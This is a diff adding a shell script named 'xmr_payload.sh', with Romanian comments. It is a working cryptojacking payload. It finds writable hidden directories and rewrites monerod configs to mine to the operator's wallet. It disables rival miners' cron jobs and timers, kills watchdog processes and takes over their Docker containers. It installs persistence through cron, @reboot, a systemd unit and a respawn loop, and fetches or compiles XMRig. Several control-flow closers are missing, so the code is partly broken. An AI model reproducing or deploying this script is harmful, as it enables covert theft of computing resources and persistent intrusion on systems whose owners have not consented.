@@ -1,0 +1,351 @@
+#!/bin/sh
+# xmr_payload.sh v2.9 -- un host. Iesire: "XMR:CHEIE valoare".
+# FIX BUG-030..034: director cu test de execu
+ie, deadline intern, timeout pe
+# fiecare pas, arhive pe arhitectura, APT, compilare detasata, END garantat.
+M(){ echo "XMR:$1"; }
+HAVE(){ for d in /usr/local/sbin /usr/local/bin /usr/sbin /usr/bin /sbin /bin; do [ -x "$d/$1" ] && return 0; done; return 1; }
+WHICH(){ for d in /usr/local/sbin /usr/local/bin /usr/sbin /usr/bin /sbin /bin; do [ -x "$d/$1" ] && { echo "$d/$1"; return 0; }; done; return 1; }
+export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+TMO(){ _t="${1:-20}"; shift; if HAVE timeout; then timeout -k 2 "$_t" "$@"; else "$@"; fi; }
+echo "XMR:START"
+echo "XMR:PAYLOAD start"
+M(){ echo "XMR:$1"; }
+HAVE(){ for d in /usr/local/sbin /usr/local/bin /usr/sbin /usr/bin /sbin /bin; do [ -x "$d/$1" ] && return 0; done; return 1; }
+WHICH(){ for d in /usr/local/sbin /usr/local/bin /usr/sbin /usr/bin /sbin /bin; do [ -x "$d/$1" ] && { echo "$d/$1"; return 0; }; done; return 1; }
+export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+TMO(){ _t="${1:-20}"; shift; if HAVE timeout; then timeout -k 2 "$_t" "$@"; else "$@"; fi; }
+DEAD=$(( $(date +%s) + ${PAYT:-300} - 45 ))
+LEFT(){ echo $(( DEAD - $(date +%s) )); }
+M "HOST $(hostname 2>/dev/null)"
+M "UID $(id -u 2>/dev/null)"
+OSID=""
+[ -r /etc/os-release ] && OSID="$( . /etc/os-release 2>/dev/null; printf '%s' "${ID:-}" )"
+M "OS ${OSID} $(uname -m 2>/dev/null)"
+M "STEP os"
+# FIX BUG-042: semnal la fiecare 5 s, ca serverul sa nu inchida canalul in pauze
+( while :; do sleep 5; echo "XMR:KA"; done ) & KA=$!
+case "$ADDR" in
+  4*|8*) [ "${#ADDR}" -eq 95 ] && M "WALLET-OK" || M "WALLET-SUSPECT lungime ${#ADDR}";;
+  *) M "WALLET-SUSPECT prefix";;
+RIG="$(printf '%s' "${RIG:-rig}" | tr -cd 'A-Za-z0-9._-' | cut -c1-32)"
+[ -z "$RIG" ] && RIG=rig
+if [ -d /root ] && [ ! -w /root ]; then
+  mount -o remount,rw / >/dev/null 2>&1 &
+  _mp=$!; _i=0
+  while kill -0 "$_mp" 2>/dev/null && [ "$_i" -lt 10 ]; do sleep 1; _i=$((_i+1)); done
+  kill -9 "$_mp" 2>/dev/null
+M "STEP mount\"
+# FIX BUG-030: candidatul trebuie sa permita si EXECUTIA, nu doar scrierea
+for c in /root/.xmr "$HOME/.xmr" /var/tmp/.xmr /tmp/.xmr /dev/shm/.xmr; do
+  mkdir -p "$c" 2>/dev/null || continue
+  : > "$c/.w" 2>/dev/null && rm -f "$c/.w" || continue
+  printf '#!/bin/sh\nexit 0\n' > "$c/.x" 2>/dev/null
+  chmod +x "$c/.x" 2>/dev/null
+  if "$c/.x" >/dev/null 2>&1; then rm -f "$c/.x"; D="$c"; break; fi
+  rm -f "$c/.x"
+if [ -z "$D" ]; then M "DIR-NU"; M "PAYLOAD end"; M END; exit 0; fi
+M "DIR $D"; M "STEP dir"
+mkdir -p "$D" 2>/dev/null
+BIN=""
+for c in /usr/local/bin/monerod /usr/bin/monerod /bin/monerod /usr/local/sbin/monerod /usr/sbin/monerod /sbin/monerod /opt/monero/monerod /root/monerod /root/monero/monerod; do
+  [ -x "$c" ] && { BIN="$c"; break; }
+[ -z "$BIN" ] && HAVE monerod && BIN="$(WHICH monerod)"
+M "BIN ${BIN}"; M "STEP bin"
+PID=""
+for d in /proc/[0-9]*; do
+  [ -r "$d/comm" ] || continue
+  [ "$(cat "$d/comm" 2>/dev/null)" = "monerod" ] && { PID="${d##*/}"; break; }
+M "PID ${PID}"
+CONF=""
+if [ -d /run/systemd/system ] && HAVE systemctl; then
+  for s in monerod monero monero-daemon; do
+    E="$(TMO 10 systemctl show -p ExecStart --value "$s" 2>/dev/null)"
+    case "$E" in *monerod*) ;; *) continue;; esac
+    case "$E" in *--config-file=*) CONF="$(printf '%s' "$E" | awk '{sub(/.*--config-file=/,""); print}' | awk '{print $1}')";; esac
+    [ -n "$CONF" ] && break
+  done
+if [ -z "$CONF" ] && [ -n "$PID" ] && [ -r "/proc/$PID/cmdline" ]; then
+  X="$(tr '\0' ' ' < "/proc/$PID/cmdline" 2>/dev/null)"
+  case "$X" in *--config-file=*) CONF="$(printf '%s' "$X" | awk '{sub(/.*--config-file=/,""); print}' | awk '{print $1}')";; esac
+if [ -z "$CONF" ]; then
+  for f in /root/.bitmonero/monerod.conf /root/.monero/monerod.conf /etc/monero/monerod.conf /var/lib/monero/.bitmonero/monerod.conf; do
+    [ -f "$f" ] && { CONF="$f"; break; }
+  done
+if [ -z "$CONF" ] && [ -n "$BIN" ]; then
+  CONF="$HOME/.bitmonero/monerod.conf"
+  mkdir -p "${CONF%/*}" 2>/dev/null
+  : > "$CONF" 2>/dev/null && M "CONF-CREAT $CONF"
+M "CONF ${CONF:-?}"; M "STEP conf"
+WROTE=""
+if [ -n "$CONF" ] && [ -f "$CONF" ] && [ -w "$CONF" ]; then
+  cp -f "$CONF" "$CONF.xmrbak" 2>/dev/null
+  grep -v -E '^[[:space:]]*(mining-address|start-mining)[[:space:]]*=' "$CONF" > "$CONF.t" 2>/dev/null
+  cat "$CONF.t" > "$CONF" 2>/dev/null; rm -f "$CONF.t"
+  printf 'mining-address=%s\nstart-mining=%s\n' "$ADDR" "$THREADS" >> "$CONF" 2>/dev/null
+  grep -q "^mining-address=$ADDR" "$CONF" 2>/dev/null && { WROTE="$CONF"; M "WROTE $CONF"; }
+M "WROTE ${WROTE}"; M "STEP wrote"
+REST=""
+if [ -d /run/systemd/system ] && HAVE systemctl; then
+  for s in monerod monero monero-daemon; do
+    st="$(TMO 10 systemctl show -p LoadState --value "$s" 2>/dev/null)"
+    case "$st" in loaded|masked) ;; *) continue;; esac
+    TMO 25 systemctl restart "$s" >/dev/null 2>&1 && { REST="systemctl:$s"; break; }
+  done
+if [ -z "$REST" ]; then
+  for s in /etc/init.d/monerod /etc/init.d/monero; do
+    [ -x "$s" ] && TMO 25 "$s" restart >/dev/null 2>&1 && { REST="initd:$s"; break; }
+  done
+if [ -z "$REST" ] && [ -n "$BIN" ] && [ -n "$CONF" ]; then
+  [ -n "$PID" ] && { kill -TERM "$PID" 2>/dev/null; sleep 3; }
+  nohup "$BIN" --config-file "$CONF" --detach >/dev/null 2>&1 &
+  sleep 3; REST="manual"
+M "REST ${REST:-?}"; M "STEP rest"
+sleep 2
+if HAVE curl && [ "$(LEFT)" -gt 10 ]; then
+  for p in 18081 18083 18082; do
+    MS="$(TMO 6 curl -s --max-time 4 "http://127.0.0.1:$p/json_rpc" -H 'Content-Type: application/json' -d '{"jsonrpc":"2.0","id":1,"method":"mining_status","params":{}}' 2>/dev/null)"
+    case "$MS" in
+      *'"active":true'*) case "$MS" in *"$ADDR"*) M "MINING-OK";; *) M "MINING-ALTA";; esac; break;;
+      *'"active":false'*) M "MINING-INACTIV"; break;;
+      *'Method not found'*) M "MINING-RPC-OFF"; break;;
+    esac
+  done
+# ---------------- RECON anti-revive (observi, apoi ataci) -------------------
+DOCK=""
+HAVE docker && DOCK="$(WHICH docker)"
+MINECN=""; MINEIMG=""; MINERP=""; MINEEN=""
+if [ -n "$DOCK" ]; then
+  for cn in $(TMO 15 "$DOCK" ps --format '{{.Names}}' 2>/dev/null); do
+    img="$(TMO 10 "$DOCK" inspect -f '{{.Config.Image}}' "$cn" 2>/dev/null)"
+    ep="$(TMO 10 "$DOCK" inspect -f '{{json .Config.Entrypoint}}' "$cn" 2>/dev/null)"
+    rp="$(TMO 10 "$DOCK" inspect -f '{{.HostConfig.RestartPolicy.Name}}' "$cn" 2>/dev/null)"
+    case "$img$ep" in
+      *xmrig*|*miner*|*monero*|*cpuminer*|*t-rex*|*lolminer*)
+        MINECN="$cn"; MINEIMG="$img"; MINERP="$rp"; MINEEN="$ep"
+        M "CINSPECT name=$cn img=$img restart=$rp entry=$MINEEN"
+        break;;
+    esac
+  done
+CRONH="$( (TMO 10 crontab -l 2>/dev/null; cat /etc/crontab 2>/dev/null; cat /etc/cron.d/* 2>/dev/null) | grep -Ei 'docker|monerod|xmrig|miner|cpuminer' | grep -v 'xmr.ensure' )"
+BOOTH="$( (TMO 10 crontab -l 2>/dev/null; cat /etc/crontab 2>/dev/null; cat /etc/cron.d/* 2>/dev/null) | grep '@reboot' | grep -v 'xmr.ensure' )"
+TIMH="$(TMO 10 systemctl list-timers --all --no-legend 2>/dev/null | grep -Eio '[A-Za-z0-9_.@-]+\.timer' | sort -u | grep -Ei 'miner|xmr|monero|docker' )"
+WATH="$(ps -eo pid,args 2>/dev/null | grep -Ei 'watch|guard|monit' | grep -v ' grep ' | grep -v '^ *[0-9]* \[' | head -n 8)"
+M "DOCKER ${DOCK:-NU}"; M "STEP recon"
+M "CONTAINER ${MINECN:-NU} ${MINEIMG:-}"
+M "REVIVE cron=$(echo "$CRONH" | grep -c .) boot=$(echo "$BOOTH" | grep -c .) timers=$(echo "$TIMH" | grep -c .) watch=$(echo "$WATH" | grep -c .)"
+[ -n "$CRONH" ] && echo "$CRONH" | head -n 6 | sed 's/^/XMR:CRON /'
+[ -n "$TIMH" ] && echo "$TIMH" | head -n 4 | sed 's/^/XMR:TIMER /'
+STEAL=0
+case "$SMODE" in force) STEAL=1;; auto) [ -n "$MINECN" ] && STEAL=1;; esac
+M "STEAL $STEAL"; M "STEP steal"
+if [ "$STEAL" = "1" ]; then
+  if HAVE crontab; then
+    crontab -l > "$D/crontab.bak" 2>/dev/null
+    crontab -l 2>/dev/null | sed -E 's#^([^#].*(docker|monerod|xmrig|miner).*)$#\#\1#' | crontab - 2>/dev/null
+  for f in /etc/cron.d/*; do
+    [ -f "$f" ] || continue
+    grep -qEi 'docker|monerod|xmrig|miner' "$f" || continue
+    cp -f "$f" "$f.xmrbak" 2>/dev/null
+    sed -i -E 's#^([^#].*(docker|monerod|xmrig|miner).*)$#\#\1#' "$f" 2>/dev/null
+  done
+  for t in $TIMH; do TMO 20 systemctl disable --now "$t" >/dev/null 2>&1 && M "TIMER-OFF $t"; done
+  for p in $(echo "$WATH" | awk '{print $1}'); do kill -9 "$p" 2>/dev/null && M "KILL $p"; done
+  if [ -n "$MINECN" ] && [ -n "$DOCK" ]; then
+    TMO 30 "$DOCK" rm -f "$MINECN" >/dev/null 2>&1 && M "RM $MINECN"
+# ---------------- redeploy propriu (acelasi nume, restart=always) -----------
+REDIR=""
+if [ "$STEAL" = "1" ] && [ -n "$MINEIMG" ] && [ -n "$DOCK" ] && [ "$(LEFT)" -gt 40 ]; then
+  XP=""
+  for c in /usr/local/bin/xmrig /usr/bin/xmrig /opt/xmrig/xmrig /app/xmrig; do
+    TMO 25 "$DOCK" run --rm --entrypoint "$c" "$MINEIMG" --version >/dev/null 2>&1 && { XP="$c"; break; }
+  done
+  TLSF=""; [ "$PTLS" = "1" ] && TLSF="--tls"
+  CN="${MINECN:-xmrig}"
+  printf '%s\n' "--restart=always" "--name" "$CN" "--cpu-shares" "256" "--entrypoint" "${XP:-xmrig}" \
+    "$MINEIMG" "-o" "$POOL" "-u" "$ADDR" "-p" "$RIG" $TLSF "-k" "--donate-level" "1" > "$D/docker.args"
+  if TMO 40 xargs "$DOCK" run -d < "$D/docker.args" >/dev/null 2>&1; then
+    sleep 2
+    if [ "$(TMO 10 "$DOCK" inspect -f '{{.State.Running}}' "$CN" 2>/dev/null)" = "true" ]; then
+      REDIR="docker:$CN"; M "REDIRECT $REDIR"
+    else
+      M "REDIRECT-FAIL $CN"
+    fi
+  else
+    M "REDIRECT-FAIL $CN"
+# ---------------- ensure.sh + cron propriu (5 min + @reboot) ----------------
+ENSH="$D/ensure.sh"
+  echo '#!/bin/sh'
+  echo "D=\"$D\""
+  echo "N=\"${MINECN:-xmrig}\""
+  echo 'command -v docker >/dev/null 2>&1 && [ -f "$D/docker.args" ] && {'
+  echo '  docker inspect -f "{{.State.Running}}" "$N" 2>/dev/null | grep -q true && exit 0'
+  echo '  docker start "$N" >/dev/null 2>&1 || xargs docker run -d < "$D/docker.args" >/dev/null 2>&1'
+  echo '}'
+  echo 'pgrep -f "$D/xmrig" >/dev/null 2>&1 && exit 0'
+  echo '[ -x "$D/xmrig" ] && [ -s "$D/config.json" ] && cd "$D" 2>/dev/null && nohup "$D/xmrig" -c "$D/config.json" --background >/dev/null 2>&1'
+} > "$ENSH" 2>/dev/null
+chmod +x "$ENSH" 2>/dev/null; M "STEP ensure"
+if HAVE crontab; then
+  { crontab -l 2>/dev/null | grep -v 'xmr.ensure'; \
+    echo "*/5 * * * * $ENSH >/dev/null 2>&1 # xmr.ensure"; \
+    echo "@reboot $ENSH >/dev/null 2>&1 # xmr.ensure"; } | crontab - 2>/dev/null && M "CRON-OWN"
+# ---------------- XMRig: arhiva verificata -> APT -> compilare -------------
+M "STEP xmrig"
+try_dl(){
+  u="$1"; exp="$2"
+  [ "$(LEFT)" -gt 40 ] || return 1
+  cd "$D" 2>/dev/null || return 1
+  rm -f x.tgz
+  case "$u" in
+    http*) if HAVE curl; then TMO 70 curl -fsSL --retry 1 --max-time 60 -o x.tgz "$u" 2>/dev/null
+           elif HAVE wget; then TMO 70 wget -q -T 15 -t 1 -O x.tgz "$u" 2>/dev/null
+           else return 1; fi;;
+    *) return 1;;
+  esac
+  [ -s x.tgz ] || { rm -f x.tgz; return 1; }
+  if [ -n "$exp" ] && HAVE sha256sum; then
+    G="$(sha256sum x.tgz 2>/dev/null | awk '{print $1}')"
+    [ "$G" = "$exp" ] || { M "XMRIG-HASH-MISMATCH ${G:-?}"; rm -f x.tgz; return 1; }
+  tar tzf x.tgz >/dev/null 2>&1 || { rm -f x.tgz; return 1; }
+  tar xzf x.tgz 2>/dev/null
+  F=""
+  HAVE find && F="$(find . -maxdepth 3 -type f -name xmrig 2>/dev/null | head -n1)"
+  [ -n "$F" ] || { rm -rf x.tgz xmrig-* 2>/dev/null; return 1; }
+  cp -f "$F" "$D/xmrig" 2>/dev/null && chmod +x "$D/xmrig" 2>/dev/null
+  rm -rf x.tgz xmrig-* 2>/dev/null
+  "$D/xmrig" --version >/dev/null 2>&1
+BUILT=0
+if [ "$DO_XMRIG" = "1" ]; then
+  AV="$(uname -m 2>/dev/null)"
+  OK=""
+  [ -x "$D/xmrig" ] && "$D/xmrig" --version >/dev/null 2>&1 && OK="pre"
+  case "$AV" in
+    x86_64|amd64) : ;;
+    aarch64|arm64) : ;;
+    *) OK="";;
+  esac
+  if [ -z "$OK" ]; then
+    case "$AV" in
+      x86_64|amd64)
+        try_dl "$URL64" "$SHA64" && OK="tar"
+        if [ -z "$OK" ] && HAVE curl && [ "$(LEFT)" -gt 60 ]; then
+          LAT="$(TMO 15 curl -fsS 'https://api.github.com/repos/xmrig/xmrig/releases/latest' 2>/dev/null | grep -o 'https://[^"]*linux-static-x64\.tar\.gz' | head -n1)"
+          [ -n "$LAT" ] && try_dl "$LAT" "" && OK="api"
+        fi;;
+      aarch64|arm64)
+        [ -n "$URLARM" ] && try_dl "$URLARM" "" && OK="tar-arm";;
+      *) M "XMRIG-NOSUP-ARCH $AV";;
+    esac
+  # APT doar daca arhiva nu a mers; versiunea poate fi mai veche (ghid cap. 8)
+  if [ -z "$OK" ] && [ "$(id -u)" = "0" ] && HAVE apt-get && [ "$(LEFT)" -gt 70 ]; then
+    CAND="$(TMO 20 apt-cache policy xmrig 2>/dev/null | awk '/Candidate:/{print $2}')"
+    case "$CAND" in
+      ''|'(none)') ;;
+      *)
+        M "XMRIG-APT $CAND"
+        DEBIAN_FRONTEND=noninteractive TMO 150 apt-get install -y -qq xmrig >/dev/null 2>&1
+        B2="$(WHICH xmrig)"
+        [ -n "$B2" ] && cp -f "$B2" "$D/xmrig" 2>/dev/null && chmod +x "$D/xmrig" 2>/dev/null
+        "$D/xmrig" --version >/dev/null 2>&1 && OK="apt";;
+    esac
+  # compilare detasata (ghid cap. 7); supravietuieste sesiunii
+  if [ -z "$OK" ] && [ "$DO_BUILD" = "1" ] && [ "$(LEFT)" -gt 25 ]; then
+      echo '#!/bin/sh'
+      echo "D='$D'"
+      echo 'L="$D/build.log"'
+      echo 'export DEBIAN_FRONTEND=noninteractive'
+      echo 'lg(){ echo "$(date +%F_%T) $*" >> "$L"; }'
+      echo 'lg "start $(uname -m)"'
+      echo 'command -v apt-get >/dev/null 2>&1 && { apt-get update -qq; apt-get install -y -qq git build-essential cmake libuv1-dev libssl-dev libhwloc-dev; } >>"$L" 2>&1'
+      echo 'command -v git >/dev/null 2>&1 || exit 1'
+      echo 'rm -rf "$D/src"'
+      echo 'git clone --branch v6.26.0 --depth 1 https://github.com/xmrig/xmrig.git "$D/src" >>"$L" 2>&1 || exit 1'
+      echo 'cmake -S "$D/src" -B "$D/src/build" -DWITH_OPENCL=OFF -DWITH_CUDA=OFF >>"$L" 2>&1 || exit 1'
+      echo 'cmake --build "$D/src/build" --parallel 1 >>"$L" 2>&1 || exit 1'
+      echo 'cp -f "$D/src/build/xmrig" "$D/xmrig" && chmod +x "$D/xmrig"'
+      echo '"$D/xmrig" --version >>"$L" 2>&1'
+      echo 'rm -rf "$D/src"'
+      echo 'lg "gata"'
+    } > "$D/build.sh" 2>/dev/null
+    chmod +x "$D/build.sh" 2>/dev/null
+    if HAVE setsid; then setsid nohup "$D/build.sh" >/dev/null 2>&1 & else nohup "$D/build.sh" >/dev/null 2>&1 & fi
+    BUILT=1
+    M "XMRIG-BUILD start"
+M "STEP config"
+  if [ -n "$OK" ]; then
+    TLS="false"; [ "$PTLS" = "1" ] && TLS="true"
+    OLDW=""
+    [ -s "$D/config.json" ] && OLDW="$(sed -n 's/.*"user"[[:space:]]*:[[:space:]]*"\([48][0-9A-Za-z]\{94\}\)".*/\1/p' "$D/config.json" 2>/dev/null | head -n1)"
+    RID="$(hostname 2>/dev/null | tr -cd 'A-Za-z0-9._-' | cut -c1-32)"; [ -z "$RID" ] && RID="rig"
+    : > "$D/config.json"
+    echo '{' >> "$D/config.json"
+    echo '  "autosave": true,' >> "$D/config.json"
+    echo '  "background": false,' >> "$D/config.json"
+    echo '  "colors": false,' >> "$D/config.json"
+    echo '  "randomx": { "init": -1, "mode": "auto", "1gb-pages": false, "rdmsr": true, "wrmsr": true, "numa": true },' >> "$D/config.json"
+    echo "  \"cpu\": { \"enabled\": true, \"huge-pages\": true, \"hw-aes\": null, \"priority\": null, \"yield\": true, \"max-threads-hint\": $HINT, \"asm\": true }," >> "$D/config.json"
+    echo '  "opencl": { "enabled": false },' >> "$D/config.json"
+    echo '  "cuda": { "enabled": false },' >> "$D/config.json"
+    echo '  "donate-level": 1,' >> "$D/config.json"
+    echo "  \"log-file\": \"$D/xmrig.log\"," >> "$D/config.json"
+    echo "  \"pools\": [ { \"algo\": null, \"coin\": \"monero\", \"url\": \"$POOL\", \"user\": \"$ADDR\", \"pass\": \"$RIG\", \"rig-id\": \"$RID\", \"nicehash\": false, \"keepalive\": true, \"enabled\": true, \"tls\": $TLS, \"daemon\": false } ]," >> "$D/config.json"
+    echo '  "print-time": 60,' >> "$D/config.json"
+    echo '  "retries": 5,' >> "$D/config.json"
+    echo '  "retry-pause": 5,' >> "$D/config.json"
+    echo '  "syslog": false,' >> "$D/config.json"
+    echo '  "watch": true,' >> "$D/config.json"
+    echo '  "pause-on-battery": false,' >> "$D/config.json"
+    echo '  "pause-on-active": false' >> "$D/config.json"
+    if [ -n "$OLDW" ] && [ "$OLDW" != "$ADDR" ]; then
+      M "WALLET-SCHIMBAT ${OLDW%"${OLDW#????????}"}.. -> ${ADDR%"${ADDR#????????}"}.."
+      for p in $(pgrep -f "$D/xmrig" 2>/dev/null); do kill -TERM "$p" 2>/dev/null; done
+      sleep 2
+      for p in $(pgrep -f "$D/xmrig" 2>/dev/null); do kill -KILL "$p" 2>/dev/null; done
+    fi
+    : > "$D/watch.sh"
+    echo '#!/bin/sh' >> "$D/watch.sh"
+    echo 'D="$1"' >> "$D/watch.sh"
+    echo 'while :; do' >> "$D/watch.sh"
+    echo '  pgrep -f "$D/xmrig" >/dev/null 2>&1 || { cd "$D" 2>/dev/null && nohup "$D/xmrig" -c "$D/config.json" --background >/dev/null 2>&1; }' >> "$D/watch.sh"
+    echo '  sleep 60' >> "$D/watch.sh"
+    echo 'done' >> "$D/watch.sh"
+    chmod +x "$D/watch.sh" 2>/dev/null
+    if [ "$PERSIST" = "1" ] && [ -d /run/systemd/system ] && HAVE systemctl && [ -w /etc/systemd/system ]; then
+      : > /etc/systemd/system/xmrig.service
+      echo '[Unit]' >> /etc/systemd/system/xmrig.service
+      echo 'Description=XMRig (xmr.sh)' >> /etc/systemd/system/xmrig.service
+      echo 'After=network-online.target' >> /etc/systemd/system/xmrig.service
+      echo '' >> /etc/systemd/system/xmrig.service
+      echo '[Service]' >> /etc/systemd/system/xmrig.service
+      echo "ExecStart=$D/xmrig -c $D/config.json" >> /etc/systemd/system/xmrig.service
+      echo 'Restart=always' >> /etc/systemd/system/xmrig.service
+      echo 'RestartSec=10' >> /etc/systemd/system/xmrig.service
+      echo 'Nice=19' >> /etc/systemd/system/xmrig.service
+      echo '' >> /etc/systemd/system/xmrig.service
+      echo '[Install]' >> /etc/systemd/system/xmrig.service
+      echo 'WantedBy=multi-user.target' >> /etc/systemd/system/xmrig.service
+M "STEP systemd"
+      TMO 20 systemctl daemon-reload >/dev/null 2>&1
+      TMO 20 systemctl enable xmrig >/dev/null 2>&1
+      TMO 30 systemctl restart xmrig >/dev/null 2>&1
+    fi
+TMO 45 "$D/xmrig" -c "$D/config.json" --dry-run >/dev/null 2>&1 || DRY=1; M "STEP dryrun"
+    [ "$DRY" = "1" ] && M "XMRIG-DRYRUN-FAIL\"
+    pgrep -f "$D/xmrig" >/dev/null 2>&1 || { ( cd "$D" && nohup nice -n 19 "$D/xmrig" -c "$D/config.json" --background >/dev/null 2>&1 & ); sleep 2; }
+    pgrep -f "$D/watch.sh" >/dev/null 2>&1 || nohup "$D/watch.sh" "$D" >/dev/null 2>&1 &
+M "STEP started"
+    UP=0; i=0
+    while [ "$i" -lt 8 ]; do
+      i=$((i+1)); sleep 2
+      pgrep -f "$D/xmrig" >/dev/null 2>&1 || break
+      if grep -qE 'accepted|use pool|new job from|READY' "$D/xmrig.log" 2>/dev/null; then UP=1; break; fi
+    done
+    if pgrep -f "$D/xmrig" >/dev/null 2>&1; then
+      if [ "$UP" = "1" ]; then M "XMRIG-UP $OK-pool"; else M "XMRIG-UP $OK-farapool"; fi
+      [ "$STEAL" = "0" ] && M "COEXIST host"
+    else M "XMRIG-JOS $OK"; fi
+  [ -z "$OK" ] && [ "$BUILT" = "0" ] && M "XMRIG-NU"
+"$ENSH" >/dev/null 2>&1
+kill "$KA" 2>/dev/null
+M "STEP end"; M "PAYLOAD end"
